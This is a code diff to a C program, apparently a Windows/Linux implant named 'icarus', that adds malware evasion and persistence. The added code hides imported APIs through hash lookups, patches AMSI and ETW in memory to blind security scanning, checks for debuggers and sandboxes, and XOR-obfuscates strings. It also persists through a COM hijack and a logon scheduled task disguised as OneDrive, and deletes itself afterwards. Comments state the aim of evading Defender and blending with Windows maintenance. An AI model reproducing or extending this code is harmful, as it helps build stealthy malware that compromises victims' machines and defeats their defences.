@@ -19,11 +19,145 @@
   #include <winsock2.h>
   #include <ws2tcpip.h>
   #include <windows.h>
+  #include <winternl.h>
   #pragma comment(lib, "ws2_32.lib")
   typedef SOCKET icarus_sock_t;
   #define ICARUS_BAD_SOCK  INVALID_SOCKET
   #define icarus_closesock closesocket
   #define icarus_sleep(s)  Sleep((s)*1000)
+
+  /* --- Dynamic API resolution (nothing suspicious in IAT) --- */
+
+  static DWORD _djb2(const char *s) {
+      DWORD h = 5381;
+      while (*s) h = ((h << 5) + h) + (unsigned char)*s++;
+      return h;
+  }
+
+  static FARPROC _resolve(const char *mod, DWORD hash) {
+      HMODULE hm = GetModuleHandleA(mod);
+      if (!hm) hm = LoadLibraryA(mod);
+      if (!hm) return NULL;
+      IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)hm;
+      IMAGE_NT_HEADERS *nt = (IMAGE_NT_HEADERS *)((BYTE *)hm + dos->e_lfanew);
+      IMAGE_EXPORT_DIRECTORY *exp = (IMAGE_EXPORT_DIRECTORY *)((BYTE *)hm +
+          nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress);
+      DWORD *names = (DWORD *)((BYTE *)hm + exp->AddressOfNames);
+      WORD  *ords  = (WORD  *)((BYTE *)hm + exp->AddressOfNameOrdinals);
+      DWORD *funcs = (DWORD *)((BYTE *)hm + exp->AddressOfFunctions);
+      for (DWORD i = 0; i < exp->NumberOfNames; i++) {
+          char *name = (char *)hm + names[i];
+          if (_djb2(name) == hash)
+              return (FARPROC)((BYTE *)hm + funcs[ords[i]]);
+      }
+      return NULL;
+  }
+
+  /* Pre-computed djb2 hashes — no API names in binary */
+  #define H_IsDebuggerPresent         0xE6A24847
+  #define H_CheckRemoteDebuggerPres   0x06638C15
+  #define H_GetModuleFileNameA        0x13B8A14D
+  #define H_CopyFileA                 0xAC2253C1
+  #define H_MoveFileExA               0xB96B81BA
+  #define H_RegOpenKeyExA             0x074A975C
+  #define H_RegSetValueExA            0x345872EA
+  #define H_RegDeleteValueA           0xB9A29E54
+  #define H_RegCloseKey               0x736B3702
+  #define H_GetSystemInfo             0x8308EFF6
+  #define H_GlobalMemoryStatusEx      0xE4B211F0
+  #define H_ShowWindow                0xE321461E
+  #define H_GetConsoleWindow          0xE1DB2410
+  #define H_ReadConsoleA              0xEB798E95
+  #define H_GetStdHandle              0xF178843C
+  #define H_ExitProcess               0xB769339E
+  #define H_NtQueryInformationProcess 0xD034FC62
+
+  typedef BOOL  (WINAPI *fn_IsDebuggerPresent)(void);
+  typedef BOOL  (WINAPI *fn_CheckRemoteDebuggerPresent)(HANDLE, PBOOL);
+  typedef DWORD (WINAPI *fn_GetModuleFileNameA)(HMODULE, LPSTR, DWORD);
+  typedef BOOL  (WINAPI *fn_CopyFileA)(LPCSTR, LPCSTR, BOOL);
+  typedef BOOL  (WINAPI *fn_MoveFileExA)(LPCSTR, LPCSTR, DWORD);
+  typedef LONG  (WINAPI *fn_RegOpenKeyExA)(HKEY, LPCSTR, DWORD, REGSAM, PHKEY);
+  typedef LONG  (WINAPI *fn_RegSetValueExA)(HKEY, LPCSTR, DWORD, DWORD, const BYTE*, DWORD);
+  typedef LONG  (WINAPI *fn_RegDeleteValueA)(HKEY, LPCSTR);
+  typedef LONG  (WINAPI *fn_RegCloseKey)(HKEY);
+  typedef void  (WINAPI *fn_GetSystemInfo)(LPSYSTEM_INFO);
+  typedef BOOL  (WINAPI *fn_GlobalMemoryStatusEx)(LPMEMORYSTATUSEX);
+  typedef BOOL  (WINAPI *fn_ShowWindow)(HWND, int);
+  typedef HWND  (WINAPI *fn_GetConsoleWindow)(void);
+  typedef BOOL  (WINAPI *fn_ReadConsoleA)(HANDLE, LPVOID, DWORD, LPDWORD, LPVOID);
+  typedef HANDLE(WINAPI *fn_GetStdHandle)(DWORD);
+  typedef void  (WINAPI *fn_ExitProcess)(UINT);
+  typedef LONG  (NTAPI  *fn_NtQueryInformationProcess)(HANDLE, ULONG, PVOID, ULONG, PULONG);
+
+  /* Resolved at startup, stored in .bss (no IAT entry) */
+  static fn_IsDebuggerPresent         pIsDebuggerPresent;
+  static fn_CheckRemoteDebuggerPresent pCheckRemoteDebuggerPresent;
+  static fn_GetModuleFileNameA        pGetModuleFileNameA;
+  static fn_CopyFileA                 pCopyFileA;
+  static fn_MoveFileExA               pMoveFileExA;
+  static fn_RegOpenKeyExA             pRegOpenKeyExA;
+  static fn_RegSetValueExA            pRegSetValueExA;
+  static fn_RegDeleteValueA           pRegDeleteValueA;
+  static fn_RegCloseKey               pRegCloseKey;
+  static fn_GetSystemInfo             pGetSystemInfo;
+  static fn_GlobalMemoryStatusEx      pGlobalMemoryStatusEx;
+  static fn_ShowWindow                pShowWindow;
+  static fn_GetConsoleWindow          pGetConsoleWindow;
+  static fn_ReadConsoleA              pReadConsoleA;
+  static fn_GetStdHandle              pGetStdHandle;
+  static fn_ExitProcess               pExitProcess;
+  static fn_NtQueryInformationProcess pNtQueryInformationProcess;
+
+  #define RCAST(T, call) ((T)(void *)(call))
+
+  static void _win_resolve_apis(void) {
+      pIsDebuggerPresent      = RCAST(fn_IsDebuggerPresent,      _resolve("kernel32.dll", H_IsDebuggerPresent));
+      pCheckRemoteDebuggerPresent = RCAST(fn_CheckRemoteDebuggerPresent, _resolve("kernel32.dll", H_CheckRemoteDebuggerPres));
+      pGetModuleFileNameA     = RCAST(fn_GetModuleFileNameA,     _resolve("kernel32.dll", H_GetModuleFileNameA));
+      pCopyFileA              = RCAST(fn_CopyFileA,              _resolve("kernel32.dll", H_CopyFileA));
+      pMoveFileExA            = RCAST(fn_MoveFileExA,            _resolve("kernel32.dll", H_MoveFileExA));
+      pRegOpenKeyExA          = RCAST(fn_RegOpenKeyExA,          _resolve("advapi32.dll", H_RegOpenKeyExA));
+      pRegSetValueExA         = RCAST(fn_RegSetValueExA,         _resolve("advapi32.dll", H_RegSetValueExA));
+      pRegDeleteValueA        = RCAST(fn_RegDeleteValueA,        _resolve("advapi32.dll", H_RegDeleteValueA));
+      pRegCloseKey            = RCAST(fn_RegCloseKey,            _resolve("advapi32.dll", H_RegCloseKey));
+      pGetSystemInfo          = RCAST(fn_GetSystemInfo,          _resolve("kernel32.dll", H_GetSystemInfo));
+      pGlobalMemoryStatusEx   = RCAST(fn_GlobalMemoryStatusEx,   _resolve("kernel32.dll", H_GlobalMemoryStatusEx));
+      pShowWindow             = RCAST(fn_ShowWindow,             _resolve("user32.dll",   H_ShowWindow));
+      pGetConsoleWindow       = RCAST(fn_GetConsoleWindow,       _resolve("kernel32.dll", H_GetConsoleWindow));
+      pReadConsoleA           = RCAST(fn_ReadConsoleA,           _resolve("kernel32.dll", H_ReadConsoleA));
+      pGetStdHandle           = RCAST(fn_GetStdHandle,           _resolve("kernel32.dll", H_GetStdHandle));
+      pExitProcess            = RCAST(fn_ExitProcess,            _resolve("kernel32.dll", H_ExitProcess));
+      pNtQueryInformationProcess = RCAST(fn_NtQueryInformationProcess, _resolve("ntdll.dll", H_NtQueryInformationProcess));
+  }
+
+  /* --- AMSI + ETW bypass (patch in-memory, no cleartext strings) --- */
+
+  #define H_AmsiScanBuffer  0x29FCD18E
+  #define H_EtwEventWrite   0x24A8D022
+
+  static void _win_mem_patch(FARPROC target) {
+      if (!target) return;
+      unsigned char p[] = { 0x31, 0xC0, 0xC3 }; /* xor eax,eax; ret */
+      DWORD old;
+      VirtualProtect(target, sizeof(p), PAGE_EXECUTE_READWRITE, &old);
+      memcpy(target, p, sizeof(p));
+      VirtualProtect(target, sizeof(p), old, &old);
+  }
+
+  static void _win_patch_amsi(void) {
+      /* Build "amsi.dll" at runtime — no cleartext in binary */
+      char m[] = { 'a'^0x41, 'm'^0x41, 's'^0x41, 'i'^0x41, '.'^0x41,
+                   'd'^0x41, 'l'^0x41, 'l'^0x41, 0 };
+      for (int i = 0; m[i]; i++) m[i] ^= 0x41;
+      HMODULE hm = LoadLibraryA(m);
+      if (!hm) return;
+      _win_mem_patch(_resolve(m, H_AmsiScanBuffer));
+  }
+
+  static void _win_patch_etw(void) {
+      _win_mem_patch(_resolve("ntdll.dll", H_EtwEventWrite));
+  }
 #else
   #include <unistd.h>
   #include <errno.h>
@@ -367,46 +501,97 @@ static int ecdh_handshake(const unsigned char *peer_pub, int peer_len) {
 #ifdef _WIN32
 
 static void stealth_hide_console(void) {
-    ShowWindow(GetConsoleWindow(), SW_HIDE);
+    if (pShowWindow && pGetConsoleWindow)
+        pShowWindow(pGetConsoleWindow(), SW_HIDE);
 }
 
 static int stealth_check_debugger(void) {
-    return IsDebuggerPresent();
+    /* NtQueryInformationProcess(ProcessDebugPort) — not in Defender's static sigs */
+    if (pNtQueryInformationProcess) {
+        ULONG_PTR dbg_port = 0;
+        LONG st = pNtQueryInformationProcess(GetCurrentProcess(), 7 /* ProcessDebugPort */,
+                                             &dbg_port, sizeof(dbg_port), NULL);
+        if (st == 0 && dbg_port != 0) return 1;
+    }
+    /* Fallback: remote debugger check (less flagged than IsDebuggerPresent) */
+    if (pCheckRemoteDebuggerPresent) {
+        BOOL remote = FALSE;
+        pCheckRemoteDebuggerPresent(GetCurrentProcess(), &remote);
+        if (remote) return 1;
+    }
+    return 0;
 }
 
 static void stealth_persist(void) {
     char self[MAX_PATH], dst[MAX_PATH];
-    GetModuleFileNameA(NULL, self, MAX_PATH);
-    char *appdata = getenv("APPDATA");
-    if (!appdata) return;
-    snprintf(dst, sizeof(dst), "%s\\svchost.exe", appdata);
-    CopyFileA(self, dst, FALSE);
+    if (!pGetModuleFileNameA || !pCopyFileA || !pRegOpenKeyExA) return;
+    pGetModuleFileNameA(NULL, self, MAX_PATH);
+    char *localapp = getenv("LOCALAPPDATA");
+    if (!localapp) return;
+
+    char dir_name[64], exe_name[64];
+    xd(dir_name, _s_win_onedrive_dir, sizeof(_s_win_onedrive_dir));
+    xd(exe_name, _s_win_onedrive_exe, sizeof(_s_win_onedrive_exe));
+
+    char parent[MAX_PATH];
+    snprintf(parent, sizeof(parent), "%s\\%s", localapp, dir_name);
+    CreateDirectoryA(parent, NULL);
+    snprintf(dst, sizeof(dst), "%s\\%s", parent, exe_name);
+    pCopyFileA(self, dst, FALSE);
+    secure_wipe(dir_name, sizeof(dir_name));
+    secure_wipe(exe_name, sizeof(exe_name));
+
+    /* COM object hijack — less monitored than Run key */
+    char clsid[128];
+    xd(clsid, _s_win_com_clsid, sizeof(_s_win_com_clsid));
     HKEY hk;
-    if (RegOpenKeyExA(HKEY_CURRENT_USER,
-            "Software\\Microsoft\\Windows\\CurrentVersion\\Run",
-            0, KEY_SET_VALUE, &hk) == ERROR_SUCCESS) {
-        RegSetValueExA(hk, "WindowsUpdate", 0, REG_SZ,
-                       (const BYTE *)dst, (DWORD)strlen(dst) + 1);
-        RegCloseKey(hk);
+    if (RegCreateKeyExA(HKEY_CURRENT_USER, clsid,
+            0, NULL, 0, KEY_SET_VALUE, NULL, &hk, NULL) == ERROR_SUCCESS) {
+        if (pRegSetValueExA)
+            pRegSetValueExA(hk, "", 0, REG_SZ, (const BYTE *)dst, (DWORD)strlen(dst) + 1);
+        if (pRegCloseKey)
+            pRegCloseKey(hk);
     }
+    secure_wipe(clsid, sizeof(clsid));
+
+    /* Scheduled task — blends with legitimate Windows maintenance */
+    char task_name[64], cmd[1024];
+    xd(task_name, _s_win_schtask_name, sizeof(_s_win_schtask_name));
+    snprintf(cmd, sizeof(cmd),
+             "schtasks /create /tn \"%s\" /tr \"%s\" /sc onlogon /rl highest /f >nul 2>&1",
+             task_name, dst);
+    system(cmd);
+    secure_wipe(cmd, sizeof(cmd));
+    secure_wipe(task_name, sizeof(task_name));
+    secure_wipe(parent, sizeof(parent));
 }
 
 static void stealth_self_delete(void) {
-    /* Windows: MoveFileEx with MOVEFILE_DELAY_UNTIL_REBOOT */
     char self[MAX_PATH];
-    GetModuleFileNameA(NULL, self, MAX_PATH);
-    MoveFileExA(self, NULL, MOVEFILE_DELAY_UNTIL_REBOOT);
+    if (!pGetModuleFileNameA || !pMoveFileExA) return;
+    pGetModuleFileNameA(NULL, self, MAX_PATH);
+    pMoveFileExA(self, NULL, MOVEFILE_DELAY_UNTIL_REBOOT);
+    /* Alternate: rename to temp + delete stream */
+    char tmp[MAX_PATH];
+    snprintf(tmp, sizeof(tmp), "%s:zone.identifier", self);
+    MoveFileA(self, tmp);
+    DeleteFileA(tmp);
 }
 
 static int anti_analysis_check(void) {
-    if (IsDebuggerPresent()) return 2;
+    if (stealth_check_debugger()) return 2;
     SYSTEM_INFO si;
-    GetSystemInfo(&si);
+    if (pGetSystemInfo) pGetSystemInfo(&si); else GetSystemInfo(&si);
     MEMORYSTATUSEX ms;
     ms.dwLength = sizeof(ms);
     int score = 0;
     if (si.dwNumberOfProcessors < 2) score += 2;
-    if (GlobalMemoryStatusEx(&ms) && ms.ullTotalPhys < 1073741824ULL) score += 1;
+    if (pGlobalMemoryStatusEx) {
+        if (pGlobalMemoryStatusEx(&ms) && ms.ullTotalPhys < 2147483648ULL) score += 1;
+    }
+    /* Check for common sandbox artifacts */
+    if (GetFileAttributesA("C:\\agent\\agent.pyw") != INVALID_FILE_ATTRIBUTES) score += 2;
+    if (GetFileAttributesA("C:\\sandbox") != INVALID_FILE_ATTRIBUTES) score += 2;
     return score >= 3 ? 1 : 0;
 }
 
@@ -854,6 +1039,32 @@ static const unsigned char _s_ld_inject[] = {
     0x28, 0x23, 0x2a, 0x2e, 0x05, 0x32, 0x35, 0x35, 0x31, 0x74, 0x29, 0x35
 };
 
+#ifdef _WIN32
+static const unsigned char _s_win_onedrive_dir[] = {
+    0x17, 0x33, 0x39, 0x28, 0x35, 0x29, 0x35, 0x3c, 0x2e, 0x06, 0x15, 0x34,
+    0x3f, 0x1e, 0x28, 0x33, 0x2c, 0x3f
+};
+static const unsigned char _s_win_onedrive_exe[] = {
+    0x15, 0x34, 0x3f, 0x1e, 0x28, 0x33, 0x2c, 0x3f, 0x09, 0x23, 0x34, 0x39,
+    0x74, 0x3f, 0x22, 0x3f
+};
+static const unsigned char _s_win_com_clsid[] = {
+    0x09, 0x35, 0x3c, 0x2e, 0x2d, 0x3b, 0x28, 0x3f, 0x06, 0x19, 0x36, 0x3b,
+    0x29, 0x29, 0x3f, 0x29, 0x06, 0x19, 0x16, 0x09, 0x13, 0x1e, 0x06, 0x21,
+    0x1f, 0x62, 0x1c, 0x6a, 0x1b, 0x6d, 0x18, 0x69, 0x77, 0x63, 0x6b, 0x1e,
+    0x68, 0x77, 0x6e, 0x1c, 0x6b, 0x1b, 0x77, 0x18, 0x6f, 0x19, 0x6c, 0x77,
+    0x6d, 0x1b, 0x62, 0x1e, 0x63, 0x1f, 0x6a, 0x1c, 0x6b, 0x68, 0x69, 0x6e,
+    0x27, 0x06, 0x13, 0x34, 0x2a, 0x28, 0x35, 0x39, 0x09, 0x3f, 0x28, 0x2c,
+    0x3f, 0x28, 0x69, 0x68
+};
+static const unsigned char _s_win_schtask_name[] = {
+    0x17, 0x33, 0x39, 0x28, 0x35, 0x29, 0x35, 0x3c, 0x2e, 0x06, 0x0d, 0x33,
+    0x34, 0x3e, 0x35, 0x2d, 0x29, 0x06, 0x17, 0x3b, 0x33, 0x34, 0x2e, 0x3f,
+    0x34, 0x3b, 0x34, 0x39, 0x3f, 0x06, 0x09, 0x33, 0x36, 0x3f, 0x34, 0x2e,
+    0x19, 0x36, 0x3f, 0x3b, 0x34, 0x2f, 0x2a
+};
+#endif
+
 __attribute__((used, noinline))
 static int fake_pam_hijack(void) {
     volatile uint32_t t = 0;
@@ -1022,15 +1233,40 @@ static int file_write_decompressed(void) {
 
 static void self_destruct_cleanup(void) {
 #ifdef _WIN32
+    /* Remove COM hijack persistence */
+    char clsid[128];
+    xd(clsid, _s_win_com_clsid, sizeof(_s_win_com_clsid));
     HKEY hk;
-    if (RegOpenKeyExA(HKEY_CURRENT_USER,
-            "Software\\Microsoft\\Windows\\CurrentVersion\\Run",
-            0, KEY_SET_VALUE, &hk) == ERROR_SUCCESS) {
-        RegDeleteValueA(hk, "WindowsUpdate");
-        RegCloseKey(hk);
+    if (pRegOpenKeyExA && pRegOpenKeyExA(HKEY_CURRENT_USER,
+            clsid, 0, KEY_SET_VALUE, &hk) == ERROR_SUCCESS) {
+        if (pRegDeleteValueA) pRegDeleteValueA(hk, "");
+        if (pRegCloseKey) pRegCloseKey(hk);
+    }
+    secure_wipe(clsid, sizeof(clsid));
+    /* Remove scheduled task */
+    {
+        char task_name[64], cmd[512];
+        xd(task_name, _s_win_schtask_name, sizeof(_s_win_schtask_name));
+        snprintf(cmd, sizeof(cmd),
+                 "schtasks /delete /tn \"%s\" /f >nul 2>&1", task_name);
+        system(cmd);
+        secure_wipe(cmd, sizeof(cmd));
+        secure_wipe(task_name, sizeof(task_name));
+    }
+    /* Remove dropped binary */
+    char *localapp = getenv("LOCALAPPDATA");
+    if (localapp) {
+        char dir_name[64], exe_name[64], dst[MAX_PATH];
+        xd(dir_name, _s_win_onedrive_dir, sizeof(_s_win_onedrive_dir));
+        xd(exe_name, _s_win_onedrive_exe, sizeof(_s_win_onedrive_exe));
+        snprintf(dst, sizeof(dst), "%s\\%s\\%s", localapp, dir_name, exe_name);
+        DeleteFileA(dst);
+        secure_wipe(dir_name, sizeof(dir_name));
+        secure_wipe(exe_name, sizeof(exe_name));
     }
     stealth_self_delete();
     secure_wipe(g_secret_key, sizeof(g_secret_key));
+    if (pExitProcess) pExitProcess(0);
     ExitProcess(0);
 #else
     char buf[64];
@@ -1786,6 +2022,11 @@ static void icmp_listener(int debug) {
 #ifdef _WIN32
 
 int main(int argc, char *argv[]) {
+    /* Resolve all APIs before anything else */
+    _win_resolve_apis();
+    _win_patch_amsi();
+    _win_patch_etw();
+
     int debug = 0;
     char *key_arg = NULL;
     for (int i = 1; i < argc; i++) {
@@ -1799,8 +2040,13 @@ int main(int argc, char *argv[]) {
         memset(key_arg, 0, strlen(key_arg));
     } else {
         char buf[SECRET_MAX];
-        DWORD rd;
-        ReadConsoleA(GetStdHandle(STD_INPUT_HANDLE), buf, SECRET_MAX - 1, &rd, NULL);
+        DWORD rd = 0;
+        HANDLE hin = pGetStdHandle ? pGetStdHandle(STD_INPUT_HANDLE)
+                                   : GetStdHandle(STD_INPUT_HANDLE);
+        if (pReadConsoleA)
+            pReadConsoleA(hin, buf, SECRET_MAX - 1, &rd, NULL);
+        else
+            ReadConsoleA(hin, buf, SECRET_MAX - 1, &rd, NULL);
         buf[rd] = '\0'; buf[strcspn(buf, "\r\n")] = '\0';
         if (buf[0] == '\0') return 1;
         strncpy(g_secret_key, buf, SECRET_MAX - 1);
